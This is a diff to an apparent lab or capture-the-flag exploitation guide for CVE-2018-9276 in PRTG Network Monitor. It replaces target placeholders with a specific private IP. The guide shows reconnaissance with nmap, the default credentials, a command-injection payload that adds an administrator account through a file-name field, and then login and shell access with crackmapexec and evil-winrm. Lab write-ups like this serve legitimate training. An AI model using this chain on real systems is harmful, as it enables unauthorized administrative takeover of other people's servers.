@@ -23,10 +23,10 @@ Exploit CVE-2018-9276, an authenticated command injection vulnerability in Paess
 
 ```bash
 # Comprehensive service and version detection
-nmap -A -Pn -p 80,443,8080 <TARGET_IP>
+nmap -A -Pn -p 80,443,8080 172.16.5.25
 
 # Look for PRTG specific banners
-nmap -sV -p 8080 <TARGET_IP> | grep -i "prtg"
+nmap -sV -p 8080 172.16.5.25 | grep -i "prtg"
 ```
 
 ## Manual
@@ -34,7 +34,7 @@ nmap -sV -p 8080 <TARGET_IP> | grep -i "prtg"
 ### Version Identification
 ```bash
 # Check HTTP headers or login page source
-curl -I http://<TARGET_IP>:8080/
+curl -I http://172.16.5.25:8080/
 # Look for: Server: PRTG/18.1.37.13946
 ```
 
@@ -112,11 +112,11 @@ After exploitation:
 
 ```bash
 # 1. Verify the new user was created and added to Administrators
-crackmapexec smb <TARGET_IP> -u pwned -p 'Pwn3d_by_PRTG!'
+crackmapexec smb 172.16.5.25 -u pwned -p 'Pwn3d_by_PRTG!'
 # Expected: (Pwn3d!) indicating successful authentication and admin rights.
 
 # 2. Establish interactive shell
-evil-winrm -i <TARGET_IP> -u pwned -p 'Pwn3d_by_PRTG!'
+evil-winrm -i 172.16.5.25 -u pwned -p 'Pwn3d_by_PRTG!'
 
 # 3. Retrieve the flag
 type C:\Users\Administrator\Desktop\flag.txt
@@ -163,11 +163,11 @@ PRTG EXPLOITATION CHAIN
 
 | Goal | Command / Action |
 |---|---|
-| Version Detection | `nmap -A -p 8080 <TARGET_IP> \| grep -i prtg` |
+| Version Detection | `nmap -A -p 8080 172.16.5.25 \| grep -i prtg` |
 | Default Creds | `prtgadmin:prtgadmin` |
 | Injection Payload | `test.txt;net user pwned Pwn3d_by_PRTG! /add;net localgroup administrators pwned /add` |
-| Verify Access | `crackmapexec smb <TARGET_IP> -u pwned -p 'Pwn3d_by_PRTG!'` |
-| Interactive Shell | `evil-winrm -i <TARGET_IP> -u pwned -p 'Pwn3d_by_PRTG!'` |
+| Verify Access | `crackmapexec smb 172.16.5.25 -u pwned -p 'Pwn3d_by_PRTG!'` |
+| Interactive Shell | `evil-winrm -i 172.16.5.25 -u pwned -p 'Pwn3d_by_PRTG!'` |
 | Cleanup User | `net user pwned /delete` |
 
 ---
